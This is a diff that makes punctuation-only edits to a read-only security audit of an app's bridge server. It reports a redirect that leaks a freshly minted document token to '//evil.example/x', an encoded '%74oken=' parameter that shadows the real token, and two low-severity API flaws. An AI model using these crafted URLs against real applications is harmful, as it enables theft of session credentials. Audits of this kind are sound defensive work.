@@ -1,4 +1,4 @@
-# Bridge trust hunt — `src/bridge/`
+# Bridge trust hunt, `src/bridge/`
 
 Read-only hunt. Scope: accessibility and document-serving code, focused on what the
 bridge accepts from the page/URL. Line numbers are from HEAD `356ea2a`.
@@ -7,7 +7,7 @@ bridge accepts from the page/URL. Line numbers are from HEAD `356ea2a`.
 
 4 findings (1 high, 1 medium, 2 low). Worst is finding 1.
 
-## 1. Worst — the seed-token redirect builds its `Location` from the raw request path,
+## 1. Worst, the seed-token redirect builds its `Location` from the raw request path,
  leaking a freshly minted document token to a foreign origin
 
 `src/bridge/server/handler.ts:87-94`
@@ -38,8 +38,7 @@ How it is reached, with no seed in the page's hands:
    `appDocument()` at `:61-71` keeps the `//evil.example/x` path, strips `window=`,
    and appends the process token with `src/bridge/window-identity.ts:147-159`
    (`currentBridgeToken()` is the seed in a built app; `src/runtime.ts:134`).
-3. The WebView navigates to `http://127.0.0.1:<port>//evil.example/x?token=<seed>` —
-   a top-level GET, so `Origin` is null, and the seed is a member of `seeds`.
+3. The WebView navigates to `http://127.0.0.1:<port>//evil.example/x?token=<seed>`, a top-level GET, so `Origin` is null, and the seed is a member of `seeds`.
 4. The branch above mints a document token and 302s to
    `//evil.example/x?token=<docToken>`; the WebView follows it off-origin.
 
@@ -62,7 +61,7 @@ kept.push(`${TOKEN_PARAM}=${encodeURIComponent(token)}`);
 `withToken` filters the literal prefix `token=`. Its reader,
 `tokenFromSearch` at `:132-137`, uses `URLSearchParams.get("token")`, which decodes
 keys. The two disagree: a page-supplied `%74oken=<value>` survives the filter, and
-because it is first in the query, `get("token")` returns it — not the token the
+because it is first in the query, `get("token")` returns it, not the token the
 bridge appended. The sibling module knows this trap and decodes keys for `window=`
 (`src/bridge/window-query.ts:29-42`), with a test at
 `src/bridge/window-identity.test.ts:60-70`; no equivalent exists for `token=`.
@@ -73,7 +72,7 @@ app-configured `window.url` carrying an encoded token key
 document request presents `stale`, so the window 401s. If the shadow value is a
 valid token the page already holds, the new document is served under that token's
 authority instead of a fresh one. Either way the invariant stated at
-`src/bridge/window-identity.ts:38-39` — the bridge defines the credential — does not
+`src/bridge/window-identity.ts:38-39`, the bridge defines the credential, does not
 hold for encoded spellings.
 
 ## 3. `crust.a11y` throws on a malformed selector instead of returning a refusal
@@ -92,7 +91,7 @@ const el = d.querySelector(sel);      // line 156, not in a try
 at `:161-170`, but neither selector call is guarded, so the public page API rejects
 with a raw exception instead of the structured answer every other failure path
 returns. Reached by any page script calling `crust.a11y.focusElement("[")` or
-`crust.a11y.pageTree("[")`. Page-local only — no cross-origin escalation — but it
+`crust.a11y.pageTree("[")`. Page-local only, no cross-origin escalation, but it
 breaks the API's own error contract.
 
 ## 4. `pageTree` walks the DOM with no node or depth cap
